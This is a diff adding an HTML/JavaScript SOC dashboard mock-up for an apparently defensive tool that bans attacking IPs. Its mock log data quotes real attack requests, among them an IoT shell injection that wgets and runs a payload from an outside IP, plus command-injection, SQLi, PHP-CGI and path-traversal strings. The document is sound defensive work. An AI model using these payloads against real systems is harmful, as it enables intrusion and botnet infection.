+      <div class="form-group">
+        <label><span>Имя ноды (`agent_id`)</span></label>
+        <input id="newAgentName" class="input mono" placeholder="edge-de-3" value="edge-de-3" />
+      </div>
+      <div class="form-group">
+        <label><span>Политика распространения банов</span></label>
+        <select id="newAgentPolicy" style="width:100%;">
+          <option value="Propagate All">Propagate All (все локальные баны в кластер)</option>
+          <option value="Critical Only">Critical Only (только Critical / KEV)</option>
+          <option value="Local Only">Local Only (только локальный бан)</option>
+        </select>
+      </div>
+      <div class="form-group">
+        <label><span>Сгенерированная команда запуска (per-agent token)</span></label>
+        <div class="code-box" id="agentCmdPreview">./attack-analyzer --mode agent \
+  --agent-id edge-de-3 \
+  --server-url https://soc.internal:9095 \
+  --agent-token ag_7f3c91a4b8e2019c4d6f \
+  --firewall --iface ens160</div>
+      </div>
+      <div style="display:flex;justify-content:flex-end;gap:8px;margin-top:14px;">
+        <button class="btn" data-close-modal="agentModal">Отмена</button>
+        <button class="btn primary" id="btnConfirmAddAgent">Создать токен и добавить ноду</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ======================== MODAL: CUSTOM RULE ======================== -->
+  <div class="modal-backdrop" id="customSigModal">
+    <div class="modal">
+      <div class="card-head">
+        <h2>❖ Добавить кастомную сигнатуру</h2>
+        <button class="btn sm ghost" data-close-modal="customSigModal">✕</button>
+      </div>
+      <div class="form-group">
+        <label><span>Название правила</span></label>
+        <input id="csName" class="input" value="Custom Admin Panel Bruteforce Trap" />
+      </div>
+      <div class="grid-2-eq" style="margin-bottom:10px;">
+        <div class="form-group" style="margin-bottom:0;">
+          <label><span>Протокол</span></label>
+          <select id="csProto" style="width:100%;"><option>HTTP</option><option>BEHAVIOR</option><option>TCP</option><option>UDP</option><option>L4</option></select>
+        </div>
+        <div class="form-group" style="margin-bottom:0;">
+          <label><span>Режим</span></label>
+          <select id="csMode" style="width:100%;"><option value="ban">Instant Ban</option><option value="audit" selected>Audit (безопасный тест)</option><option value="strike">Strike</option></select>
+        </div>
+      </div>
+      <div class="form-group">
+        <label><span>Паттерн (URI / Header / Hex)</span></label>
+        <input id="csPattern" class="input mono" value="path_prefix: /internal-debug-panel" />
+      </div>
+      <div style="display:flex;justify-content:flex-end;gap:8px;margin-top:14px;">
+        <button class="btn" data-close-modal="customSigModal">Отмена</button>
+        <button class="btn primary" id="btnConfirmCustomSig">Сохранить и Hot-Reload</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+  <script>
+    const $ = (id) => document.getElementById(id);
+    const esc = (s) => String(s ?? '').replace(/[&<>"']/g, (c) => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+    const nowTime = () => new Date().toLocaleTimeString('ru-RU', { hour12: false });
+
+    function toast(msg) {
+      const el = $('toast');
+      el.textContent = msg;
+      el.classList.add('show');
+      clearTimeout(toast._t);
+      toast._t = setTimeout(() => el.classList.remove('show'), 3200);
+    }
+
+    // ==================== MOCK STATE ====================
+    let underAttack = false;
+    let termPaused = false;
+    let nodeFilter = null;
+    let countryFilter = null;
+    let activeForensic = null;
+    let dropsCount = 42918;
+
+    // Exact Equirectangular geographic projection (lon [-180..180], lat [82..-58] -> 1000x500)
+    function geoProj(lon, lat) {
+      return [
+        +(((lon + 180) / 360) * 1000).toFixed(1),
+        +(((82 - lat) / 140) * 500).toFixed(1)
+      ];
+    }
+
+    // Realistic geographic continent & major island outlines in [lon, lat] degrees
+    const WORLD_LAND_POLYS = [
+      // North & Central America
+      [[-168,65],[-162,70],[-155,71],[-140,70],[-126,70],[-114,68],[-96,69],[-85,68],[-90,63],[-94,59],[-87,56],[-80,52],[-78,56],[-78,62],[-68,60],[-63,58],[-56,52],[-60,46],[-66,44],[-70,42],[-74,40],[-76,35],[-81,31],[-80,25],[-82,25],[-83,29],[-89,30],[-95,29],[-97,26],[-97,21],[-94,18],[-90,21],[-87,21],[-88,16],[-83,15],[-83,10],[-78,8],[-80,8],[-84,9],[-88,13],[-93,15],[-100,17],[-105,20],[-108,24],[-112,31],[-114,31],[-110,23],[-112,24],[-117,32],[-121,35],[-124,40],[-124,48],[-130,54],[-138,59],[-148,61],[-154,58],[-162,55],[-166,60]],
+      // Greenland
+      [[-52,60],[-43,60],[-36,66],[-22,70],[-18,77],[-24,82],[-42,83],[-58,81],[-70,77],[-60,72],[-54,67]],
+      // Cuba & Hispaniola
+      [[-84.5,22],[-79,23],[-74.5,20],[-77,20],[-82,22]],
+      [[-74,19],[-68.5,18.5],[-71,17.8],[-74,18.3]],
+      // South America
+      [[-78,9],[-75,11],[-70,12],[-62,10],[-52,4],[-49,0],[-41,-3],[-35,-6],[-35,-10],[-39,-15],[-41,-22],[-46,-24],[-49,-28],[-53,-34],[-58,-38],[-64,-42],[-67,-47],[-68,-54],[-73,-53],[-75,-46],[-73,-38],[-71,-30],[-70,-18],[-76,-14],[-81,-5],[-80,1],[-78,5]],
+      // Iceland
+      [[-24,65],[-18,66.2],[-13.5,65.2],[-15,63.8],[-22,63.8]],
+      // Great Britain
+      [[-5.5,50],[-1,50.8],[1.7,52.5],[0,54],[-2,56],[-3,58.6],[-5.5,58],[-5.5,55],[-3.5,53.4],[-5,51.5]],
+      // Ireland
+      [[-10,51.6],[-6,52.2],[-5.8,54.8],[-8.5,55.2],[-10.2,53.5]],
+      // Continental Europe + Asia (Eurasia)
+      [[-9,37],[-9,43],[-2,43.4],[-4.5,48],[2,51],[5,53.5],[8.5,54],[8.2,57],[10.6,57.7],[12,55.5],[14,54],[19,54.5],[21,56],[24,57],[24,59.5],[28,60],[21,61],[21,65],[18,63],[16,58],[13,56],[11,59],[5.5,59],[5,62],[10,64],[14,68],[20,70],[26,71],[31,70],[40,67],[44,68],[58,70],[68,73],[82,73],[104,77],[124,73],[142,72],[165,69],[178,66],[172,62],[162,60],[162,56],[156,51],[158,58],[145,59],[136,54],[140,48],[135,44],[131,42],[129,35],[126,35],[126,38],[124,40],[121,39],[118,39],[122,37],[120,35],[122,31],[120,27],[116,23],[110,20],[108,16],[109,12],[105,9],[102,12],[100,13],[103,2],[104,1.3],[100,5],[98,10],[96,16],[92,21],[88,22],[85,20],[80,15],[80,10],[77.5,8],[75,12],[73,19],[69,23],[66,25],[60,25],[56,27],[52,25],[50,29],[48,30],[50,26],[56,24],[59,22],[54,17],[44,12.5],[41,17],[35,28],[34,31],[36,36],[30,36.5],[27,37],[26,40],[29,41],[28,44],[31,46],[36,46],[39,44],[41,41.5],[36,41.5],[28,41],[24,40],[23,37],[20,39],[18,42],[14,45.5],[12.5,44],[16,41],[18.5,40],[15.5,38],[13,41.5],[9,44.4],[5,43.3],[3,42.4],[0,39],[-2,36.8],[-5.6,36]],
+      // Sicily & Sardinia
+      [[12.5,38],[15.5,38.2],[15,36.7]],
+      [[8.2,41],[9.8,41],[9.5,39],[8.3,39]],
+      // Africa
+      [[-6,35.8],[3,36.8],[10.5,37],[11,33],[16,31.5],[20,32],[25,31.5],[32.5,31.2],[34,28],[38,21],[43,12.5],[51.2,11.8],[49,6],[41,-2],[40,-10],[40.5,-15],[35,-20],[32.5,-26],[28,-33],[20,-34.8],[18.3,-34],[15,-26],[12,-17],[13,-12],[12,-6],[9,0],[9,4],[3,6],[-4,5],[-8,4.5],[-13,8],[-17.4,14.7],[-16,21],[-13,27],[-10,31]],
+      // Madagascar
+      [[49.2,-12],[50.4,-15],[47.2,-25],[44,-25],[44,-18],[47,-14]],
+      // Sri Lanka
+      [[80,9.8],[81.8,7.5],[80.5,6],[79.8,7.5]],
+      // Japan (Honshu + Hokkaido + Kyushu)
+      [[130,31.5],[131.5,34],[136,34.5],[140.8,35.8],[141.5,39.5],[140.5,41.3],[138,38],[135,35.6],[131,34.2]],
+      [[140,42],[145.5,43.5],[144,45],[141,45.2],[140,43]],
+      // Taiwan & Philippines
+      [[120.2,22.2],[121.8,25.2],[121.5,22.5]],
+      [[120,18.5],[122.5,18],[124,13],[126,8],[123,7],[121,12],[120,15]],
+      // Sumatra, Java, Borneo, Sulawesi, New Guinea
+      [[95.3,5.5],[99,3.5],[104,-2],[105.5,-5.8],[102,-4],[97.5,1]],
+      [[105.5,-6.2],[114.4,-7.8],[114,-8.7],[106,-7.2]],
+      [[109,1.5],[116,6.8],[118.5,5],[117,-3],[111,-3.5],[109,-1]],
+      [[119,-5],[121,-1],[125,1.5],[123,-1],[122,-5]],
+      [[131,-1.5],[138,-2],[147,-7],[150,-10],[144,-8.5],[138,-8],[133,-4]],
+      // Australia & Tasmania
+      [[114,-22],[122,-18],[129,-15],[131,-12],[136,-12],[136,-15],[141,-16],[142.5,-11],[146,-18],[150,-23],[153.5,-28],[151,-34],[149,-37.5],[144,-38.5],[138,-35.5],[135,-34],[129,-32],[122,-34],[115,-34],[114,-27]],
+      [[145,-41],[148,-41],[147,-43.4],[145.5,-43]],
+      // New Zealand
+      [[173,-35],[178,-37.5],[175,-41.5],[173,-39]],
+      [[171,-41],[174,-42],[170,-46],[167,-46],[169,-43]]
+    ];
+
+    function initWorldMapBase() {
+      // Graticule lines + degree labels
+      let grid = '';
+      for (let lat = -30; lat <= 60; lat += 30) {
+        const [, y] = geoProj(0, lat);
+        const isEq = lat === 0;
+        grid += `<line x1="0" y1="${y}" x2="1000" y2="${y}" stroke="${isEq ? 'rgba(56,189,248,0.16)' : 'rgba(56,189,248,0.07)'}" stroke-width="1" ${isEq ? 'stroke-dasharray="4 6"' : ''}/>`;
+        grid += `<text x="8" y="${y - 4}" fill="rgba(148,163,184,0.38)" font-size="9" font-family="ui-monospace,monospace">${lat === 0 ? '0° EQ' : (lat > 0 ? lat + '°N' : (-lat) + '°S')}</text>`;
+      }
+      for (let lon = -120; lon <= 120; lon += 60) {
+        const [x] = geoProj(lon, 0);
+        grid += `<line x1="${x}" y1="0" x2="${x}" y2="500" stroke="rgba(56,189,248,0.07)" stroke-width="1"/>`;
+        grid += `<text x="${x + 4}" y="492" fill="rgba(148,163,184,0.35)" font-size="9" font-family="ui-monospace,monospace">${lon === 0 ? '0°' : (lon > 0 ? lon + '°E' : (-lon) + '°W')}</text>`;
+      }
+      $('worldGridLayer').innerHTML = grid;
+
+      // Render accurate vector coastlines
+      $('worldLandLayer').innerHTML = WORLD_LAND_POLYS.map((poly) => {
+        const d = poly.map((pt, i) => {
+          const [x, y] = geoProj(pt[0], pt[1]);
+          return (i === 0 ? 'M' : 'L') + x + ',' + y;
+        }).join(' ') + ' Z';
+        return `<path d="${d}"/>`;
+      }).join('');
+
+      // Render protected Edge Cluster Hubs at exact real lon/lat
+      const eu = geoProj(8.68, 50.11);   // Frankfurt
+      const us = geoProj(-74.00, 40.71); // New York
+      $('worldHubsLayer').innerHTML = `
+        <circle cx="${eu[0]}" cy="${eu[1]}" r="6.5" fill="#00d4aa" stroke="#ffffff" stroke-width="1.6"/>
+        <circle cx="${eu[0]}" cy="${eu[1]}" r="14" fill="none" stroke="#00d4aa" stroke-width="1.2" opacity="0.6"/>
+        <text x="${eu[0]}" y="${eu[1] - 18}" text-anchor="middle" fill="#5eead4" font-size="10" font-weight="800" font-family="ui-monospace,monospace">EU HUB (DE/NL)</text>
+        <circle cx="${us[0]}" cy="${us[1]}" r="6" fill="#38bdf8" stroke="#ffffff" stroke-width="1.4"/>
+        <circle cx="${us[0]}" cy="${us[1]}" r="12.5" fill="none" stroke="#38bdf8" stroke-width="1.1" opacity="0.55"/>
+        <text x="${us[0]}" y="${us[1] - 16}" text-anchor="middle" fill="#7dd3fc" font-size="9.5" font-weight="800" font-family="ui-monospace,monospace">US EDGE (NY)</text>
+      `;
+    }
+
+    const countryMeta = {
+      CN: { flag: '🇨🇳', name: 'China',         lon: 116.4, lat: 39.9,  hub: 'eu', asn: 'AS4134 Chinanet' },
+      US: { flag: '🇺🇸', name: 'United States', lon: -98.5, lat: 39.8,  hub: 'us', asn: 'AS14061 DigitalOcean' },
+      NL: { flag: '🇳🇱', name: 'Netherlands',   lon: 4.9,   lat: 52.4,  hub: 'eu', asn: 'AS202425 Hostinger' },
+      DE: { flag: '🇩🇪', name: 'Germany',       lon: 10.4,  lat: 51.2,  hub: 'eu', asn: 'AS24940 Hetzner' },
+      BR: { flag: '🇧🇷', name: 'Brazil',        lon: -46.6, lat: -23.5, hub: 'us', asn: 'AS26599 Telefonica BR' },
+      SG: { flag: '🇸🇬', name: 'Singapore',     lon: 103.8, lat: 1.35,  hub: 'eu', asn: 'AS132203 Tencent SG' },
+      IN: { flag: '🇮🇳', name: 'India',         lon: 72.9,  lat: 19.1,  hub: 'eu', asn: 'AS55836 Reliance Jio' },
+      VN: { flag: '🇻🇳', name: 'Vietnam',       lon: 106.7, lat: 10.8,  hub: 'eu', asn: 'AS45899 VNPT' },
+      LOG: { flag: '📄', name: 'bot-net.ipset.txt', lon: 37.6, lat: 55.8, hub: 'eu', asn: 'Offline Log (no MMDB)' },
+      RU: { flag: '🇷🇺', name: 'Russia',        lon: 37.6,  lat: 55.8,  hub: 'eu', asn: 'AS12389 Rostelecom' }
+    };
+
+    // Exact aggregate breakdown from /Users/anton/Downloads/bot-net.ipset.txt (50,804 unique IPv4)
+    const LOG_BREAKDOWN = [
+      { key: 'CVE-2023-34409', label: 'Percona PMM Traversal', count: 38260, pct: 75.3, sev: 'crit', note: 'POST /graph/%2e%2e/v1/management/' },
+      { key: 'EXTRACTVALUE',   label: 'SQLi (Payment Webhook)', count: 4050,  pct: 8.0,  sev: 'crit', note: 'GET /pay_systems/...+AND+EXTRACTVALUE' },
+      { key: 'flash_call',     label: 'Flash-Call / OTP Abuse', count: 2751,  pct: 5.4,  sev: 'high', note: 'POST /send_flash_call, /verify_flash_call/*' },
+      { key: 'login_by_mobile',label: 'Code & Password Brute',  count: 2259,  pct: 4.4,  sev: 'high', note: 'POST /login_by_mobile, /password/email' },
+      { key: '.php.',          label: 'Secrets & Backup Leaks', count: 518,   pct: 1.0,  sev: 'high', note: '/.env, /.git/config, .php.bak, .php.inc' },
+      { key: 'eval-stdin.php', label: 'PHPUnit RCE (CVE-2017-9841)', count: 195, pct: 0.4, sev: 'crit', note: 'vendor/phpunit/.../eval-stdin.php' },
+      { key: 'admin/main',     label: 'Admin Panel Brute',      count: 181,   pct: 0.4,  sev: 'high', note: 'POST /admin/main (302/500)' },
+      { key: '(X(A))',         label: 'NemesIIS (CVE-2026-142748)', count: 80, pct: 0.2, sev: 'crit', note: '/(X(A))/...%E2%80%A8...End Sub' },
+      { key: 'boaform',        label: 'Boa / CGI / OpenVPN',    count: 72,    pct: 0.1,  sev: 'high', note: '/boaform/admin/formLogin, /cgi-bin/admin/cmd' },
+      { key: 'CONNECT',        label: 'Open-Proxy CONNECT',     count: 32,    pct: 0.1,  sev: 'med',  note: 'CONNECT example.com:443 HTTP/1.1' },
+      { key: 'Mozi',           label: 'JAWS / Mozi / IoT RCE',  count: 18,    pct: 0.04, sev: 'crit', note: 'TBK DVR, Netgear, /shell?wget+jaws' },
+      { key: '203.0.113.',       label: 'Whitelist Saved (No Ban)', count: 74,  pct: 0.15, sev: 'teal', note: '203.0.113.0/24 incl. Grafana .128.40' }
+    ];
+
+    const state = {
+      countries: [
+        { code: 'CN', probes: 1428, bans: 44, mbps: 48.2, sev: 'crit', src: 'NetFlow v9 + src_country', policy: 'Strict' },
+        { code: 'NL', probes: 984,  bans: 31, mbps: 29.4, sev: 'crit', src: 'IPFIX RFC7011',            policy: 'Monitor' },
+        { code: 'US', probes: 812,  bans: 24, mbps: 21.8, sev: 'high', src: 'NetFlow v9 + MMDB',        policy: 'Monitor' },
+        { code: 'BR', probes: 640,  bans: 19, mbps: 18.6, sev: 'crit', src: 'IPFIX RFC7011',            policy: 'Strict' },
+        { code: 'DE', probes: 495,  bans: 14, mbps: 12.1, sev: 'high', src: 'NetFlow v5 + MMDB',        policy: 'Monitor' },
+        { code: 'SG', probes: 372,  bans: 11, mbps: 9.7,  sev: 'high', src: 'NetFlow v9 + src_country', policy: 'Monitor' },
+        { code: 'VN', probes: 288,  bans: 9,  mbps: 14.3, sev: 'crit', src: 'IPFIX RFC7011',            policy: 'Geo-Block' },
+        { code: 'IN', probes: 215,  bans: 6,  mbps: 6.4,  sev: 'med',  src: 'NetFlow v5 + MMDB',        policy: 'Monitor' }
+      ],
+      incidents: [
+        {
+          id: 'log_pmm_001', time: '00:10:19', node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT',
+          ip: '1.0.128.119', country: 'LOG', countrySrc: 'bot-net.ipset.txt (23/Dec/2026 • 38,260 IPs)', sigId: 'SIG-KEV-2023-34409', cve: 'CVE-2023-34409', kev: true, epss: '0.89', mitre: 'T1190',
+          smokescreen: true, title: '[LOG] Percona PMM Path Traversal / Auth Bypass',
+          target: 'POST /graph/%2e%2e/v1/management/Actions/Get', matchedPart: '/graph/%2e%2e/v1/management/',
+          raw: '1.0.128.119 - - [23/Dec/2026:00:10:19 +0300] "POST /graph/%2e%2e/v1/management/Actions/Get HTTP/1.1" 200 590 "-" "curl/8 (x6)',
+          action: 'decoded_traversal + instant_ban + @blocked_v4 (38,260 IPs in wave)'
+        },
+        {
+          id: 'log_nemesiis_002', time: '08:07:47', node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT',
+          ip: '103.127.30.251', country: 'LOG', countrySrc: 'bot-net.ipset.txt (18/Dec/2026 • 80 IPs)', sigId: 'SIG-KEV-2026-142748', cve: 'CVE-2026-142748', kev: true, epss: '0.96', mitre: 'T1190',
+          smokescreen: false, title: '[LOG] NemesIIS ASP.NET Cookieless RCE',
+          target: 'GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub', matchedPart: '/(X(A))/ + %E2%80%A8 + End Sub',
+          raw: '103.127.30.251 - - [18/Dec/2026:08:07:47 +0300] "GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A (x38)',
+          action: 'instant_ban + VIP_LANE + cluster_sync'
+        },
+        {
+          id: 'log_sqli_003', time: '00:27:45', node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT',
+          ip: '1.0.128.54', country: 'LOG', countrySrc: 'bot-net.ipset.txt (23/Dec/2026 • 4,050 IPs)', sigId: 'SIG-CRS-942100', cve: 'CWE-89', kev: false, epss: '—', mitre: 'T1190',
+          smokescreen: true, title: '[LOG] Error-Based SQLi (EXTRACTVALUE) on Payment Endpoint',
+          target: 'GET /pay_systems/arbital/sberbank?action=payment&number=115296%27+AND+EXTRA', matchedPart: '%27+AND+EXTRACTVALUE',
+          raw: '1.0.128.54 - - [23/Dec/2026:00:27:45 +0300] "GET /pay_systems/arbital/sberbank?action=payment&number=115296%27+AND+EXTRA',
+          action: 'owasp_crs_942100 + instant_ban (4,050 IPs in wave)'
+        },
+        {
+          id: 'log_phpcgi_004', time: '03:09:53', node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT',
+          ip: '51.159.5.6', country: 'LOG', countrySrc: 'bot-net.ipset.txt (19/Dec/2026 • x43 repeats)', sigId: 'SIG-KEV-2024-4577', cve: 'CVE-2024-4577', kev: true, epss: '0.95', mitre: 'T1190',
+          smokescreen: false, title: '[LOG] PHP-CGI Double-Encoded Argument Injection',
+          target: 'POST /index.php?%25ADd+allow_url_include%3D1', matchedPart: '%25ADd+allow_url_include%3D1',
+          raw: '51.159.5.6 - - [19/Dec/2026:03:09:53 +0300] "POST /index.php?%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp (x43)',
+          action: 'double_decode_hit + instant_ban + cluster_sync'
+        },
+        {
+          id: 'log_tbk_005', time: '17:38:36', node: 'edge-eu-1', proto: 'HTTP', sev: 'CRIT',
+          ip: '160.119.71.100', country: 'LOG', countrySrc: 'bot-net.ipset.txt (05/Dec/2026 • x178 repeats)', sigId: 'SIG-KEV-2024-3721', cve: 'CVE-2024-3721', kev: true, epss: '0.91', mitre: 'T1059',
+          smokescreen: false, title: '[LOG] TBK DVR Command Injection (Botnet Loader)',
+          target: 'POST /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___', matchedPart: '___S_O_S_T_R_E_A_MAX___',
+          raw: '160.119.71.100 - - [05/Dec/2026:17:38:36 +0300] "POST /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=cd%20% (x178)',
+          action: 'instant_ban + @blocked_v4 + cluster_sync'
+        },
+        {
+          id: 'log_flash_006', time: '19:21:05', node: 'web-prod-1', proto: 'BEHAVIOR', sev: 'HIGH',
+          ip: '1.55.204.59', country: 'LOG', countrySrc: 'bot-net.ipset.txt (22/Dec/2026 • 2,751 IPs)', sigId: 'SIG-BEH-FLASH-01', cve: 'BUSINESS-LOGIC', kev: false, epss: '—', mitre: 'T1110',
+          smokescreen: false, title: '[LOG] Flash-Call / OTP Pumping Abuse',
+          target: 'POST /send_flash_call (HTTP 500)', matchedPart: 'rate > 3/60s + status 500/422',
+          raw: '1.55.204.59 - - [22/Dec/2026:19:21:05 +0300] "POST /send_flash_call HTTP/1.1" 500 75721 "https://my.pinspb.ru/login" "py',
+          action: 'behavioral_rate_limit + strike -> ban'
+        },
+        {
+          id: 'atk_001422_901', time: '00:14:22', node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT',
+          ip: '45.155.205.88', country: 'NL', countrySrc: 'Header X-Src-Country', sigId: 'SIG-KEV-2025-55182', cve: 'CVE-2025-55182', kev: true, epss: '0.94', mitre: 'T1190',
+          smokescreen: true, title: 'React2Shell RSC Server Action Exploit',
+          target: 'POST /', matchedPart: 'Header: Next-Action: 40a1b2c3f9e0',
+          raw: 'POST / HTTP/1.1\nHost: app.example.com\nX-Src-Country: NL\nNext-Action: 40a1b2c3f9e0\nRsc: 1\nUser-Agent: Mozilla/5.0 React2Shell-Scanner/1.2',
+          action: 'deceptive_decoy + nftables @blocked_v4 + cluster_sync'
+        },
+        {
+          id: 'atk_001358_884', time: '00:13:58', node: 'edge-eu-1', proto: 'UDP', sev: 'CRIT',
+          ip: '185.220.101.42', country: 'DE', countrySrc: 'MaxMind MMDB (0.08µs)', sigId: 'SIG-UDP-DPI-001', cve: 'DPI-PROBE', kev: false, epss: '—', mitre: 'T1595',
+          smokescreen: false, title: '148B Active DPI Unobfuscated Probe',
+          target: 'UDP :51821', matchedPart: 'Len=148B Magic=0x01000000',
+          raw: '01 00 00 00 de ad be ef 43 45 4e 53 59 53 5f 44 50 49 5f 50 52 4f 42 45 ... (148 bytes)',
+          action: 'mimic_quic_h3 (38B <= 148B) + auto_blocked_ip'
+        }
+      ],
+      logs: [
+        { id: 'log_pmm_001',      time: '00:10:19', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', ip: '1.0.128.119',    proto: 'HTTP',     msg: 'POST /graph/%2e%2e/v1/management/Actions/Get (CVE-2023-34409 PMM, x6)' },
+        { id: 'log_pmm_wl',       time: '16:20:51', tag: 'WL',   cls: 'is-shield', node: 'web-prod-1', country: 'LOG', ip: '203.0.113.40', proto: 'HTTP',     msg: 'SKIP WHITELIST 203.0.113.0/24 — POST /v1/inventory/Services/ListTypes (Grafana admin, x27)' },
+        { id: 'log_nemesiis_002', time: '08:07:47', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', ip: '103.127.30.251', proto: 'HTTP',     msg: 'GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub (NemesIIS CVE-2026-142748, x38)' },
+        { id: 'log_sqli_003',     time: '00:27:45', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', ip: '1.0.128.54',     proto: 'HTTP',     msg: 'GET /pay_systems/arbital/sberbank?number=115296%27+AND+EXTRACTVALUE (SQLi CWE-89)' },
+        { id: 'log_phpcgi_004',   time: '03:09:53', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', ip: '51.159.5.6',     proto: 'HTTP',     msg: 'POST /index.php?%25ADd+allow_url_include%3D1 (PHP-CGI CVE-2024-4577, x43)' },
+        { id: 'log_tbk_005',      time: '17:38:36', tag: 'CRIT', cls: 'is-crit',   node: 'edge-eu-1',  country: 'LOG', ip: '160.119.71.100', proto: 'HTTP',     msg: 'POST /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___ (TBK DVR CVE-2024-3721, x178)' },
+        { id: 'log_netgear_007',  time: '12:01:00', tag: 'CRIT', cls: 'is-crit',   node: 'edge-eu-1',  country: 'LOG', ip: '103.82.120.207', proto: 'HTTP',     msg: 'GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget (CVE-2024-12847)' },
+        { id: 'log_phpunit_008',  time: '00:10:15', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', ip: '102.55.82.33',   proto: 'HTTP',     msg: 'GET /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php (PHPUnit CVE-2017-9841)' },
+        { id: 'log_sccp_009',     time: '01:02:53', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', ip: '104.248.50.110', proto: 'HTTP',     msg: 'GET /wp-admin/admin-ajax.php?action=ays_sccp_results_export_file (CVE-2021-24931, x82)' },
+        { id: 'log_jaws_010',     time: '00:49:10', tag: 'CRIT', cls: 'is-crit',   node: 'edge-eu-1',  country: 'LOG', ip: '113.28.185.165', proto: 'HTTP',     msg: 'GET /shell?cd+/tmp;rm+-rf+*;wget+130.12.183.210/jaws;sh+/tmp/jaws (JAWS/Mozi RCE)' },
+        { id: 'log_flash_006',    time: '19:21:05', tag: 'WARN', cls: '',          node: 'web-prod-1', country: 'LOG', ip: '1.55.204.59',    proto: 'BEHAVIOR', msg: 'POST /send_flash_call 500 (flash_call_abuse — 2,751 IPs in bot-net.ipset.txt)' },
+        { id: 'log_otp_011',      time: '10:10:38', tag: 'WARN', cls: '',          node: 'web-prod-1', country: 'LOG', ip: '1.0.128.76',     proto: 'BEHAVIOR', msg: 'POST /verify_flash_call/01a2a1bb-... 422 (code_brute OTP guessing, x2)' },
+        { id: 'log_brute_012',    time: '02:06:48', tag: 'WARN', cls: '',          node: 'web-prod-1', country: 'LOG', ip: '1.10.186.67',    proto: 'BEHAVIOR', msg: 'POST /login_by_mobile 302 (code_brute credential stuffing, 2,259 IPs)' },
+        { id: 'log_admin_013',    time: '21:06:05', tag: 'WARN', cls: '',          node: 'web-prod-1', country: 'LOG', ip: '101.109.113.64', proto: 'BEHAVIOR', msg: 'POST /admin/main 302 (admin_brute, 181 IPs in log, x4)' },
+        { id: 'log_bak_014',      time: '21:01:36', tag: 'WARN', cls: '',          node: 'web-prod-1', country: 'LOG', ip: '1.179.230.98',   proto: 'HTTP',     msg: 'GET /config.php.bak 200 (Backup exposure — .php.bak/.php.inc, 518 IPs)' },
+        { id: 'log_inc_015',      time: '07:53:08', tag: 'WARN', cls: '',          node: 'web-prod-1', country: 'LOG', ip: '1.65.254.50',    proto: 'HTTP',     msg: 'GET /app/controllers/pay_systems/sberbank_webhook.php.inc 200 (Backup leak)' },
+        { id: 'log_git_016',      time: '02:35:41', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', ip: '101.43.144.102', proto: 'HTTP',     msg: 'GET /.git/config 200 (Secret exposure, x161)' },
+        { id: 'log_boa_017',      time: '00:29:28', tag: 'WARN', cls: '',          node: 'edge-eu-1',  country: 'LOG', ip: '101.53.233.118', proto: 'HTTP',     msg: 'GET /boaform/admin/formLogin?username=adminisp&psd=adminisp (Boa IoT probe)' },
+        { id: 'log_proxy_018',    time: '03:08:56', tag: 'WARN', cls: '',          node: 'edge-eu-1',  country: 'LOG', ip: '107.175.71.126', proto: 'HTTP',     msg: 'CONNECT example.com:443 HTTP/1.1 (open_proxy_connect, 32 IPs, x9)' },
+        { id: 'log_nft_batch',    time: '00:10:20', tag: 'NFT',  cls: 'is-shield', node: 'control-eu', country: 'LOG', ip: '122.154.199.0/24', proto: 'L4',     msg: 'IMPORT bot-net.ipset.txt: 50,804 IPs -> 74 WL SKIPPED (203.0.113.0/24) -> SYNC 3/3' },
+        { id: 'atk_001422_901',   time: '00:14:22', tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'NL',  ip: '45.155.205.88',  proto: 'HTTP',     msg: 'POST / Next-Action (React2Shell CVE-2025-55182) [SMOKESCREEN]' },
+        { id: 'atk_001358_884',   time: '00:13:58', tag: 'CRIT', cls: 'is-crit',   node: 'edge-eu-1',  country: 'DE',  ip: '185.220.101.42', proto: 'UDP',      msg: 'UDP:51821 148B DPI ACTIVE PROBE -> mimic_quic_h3 + banned' }
+      ],
+      bans: [
+        { ip: '122.154.199.0/24', country: 'LOG', type: 'CIDR /24', src: 'bot-net.ipset.txt', reason: 'Top botnet /24 (77 IPs — PMM / SQLi wave)', ttl: '72h 00m' },
+        { ip: '210.206.6.0/24',   country: 'LOG', type: 'CIDR /24', src: 'bot-net.ipset.txt', reason: 'Top botnet /24 (63 IPs — PMM / SQLi wave)', ttl: '72h 00m' },
+        { ip: '185.117.225.0/24', country: 'LOG', type: 'CIDR /24', src: 'bot-net.ipset.txt', reason: 'Top botnet /24 (43 IPs — PMM traversal)', ttl: '72h 00m' },
+        { ip: '2.54.104.0/24',    country: 'LOG', type: 'CIDR /24', src: 'bot-net.ipset.txt', reason: 'Top botnet /24 (41 IPs — PMM traversal)', ttl: '72h 00m' },
+        { ip: '122.154.246.0/24', country: 'LOG', type: 'CIDR /24', src: 'bot-net.ipset.txt', reason: 'Top botnet /24 (40 IPs — PMM traversal)', ttl: '72h 00m' },
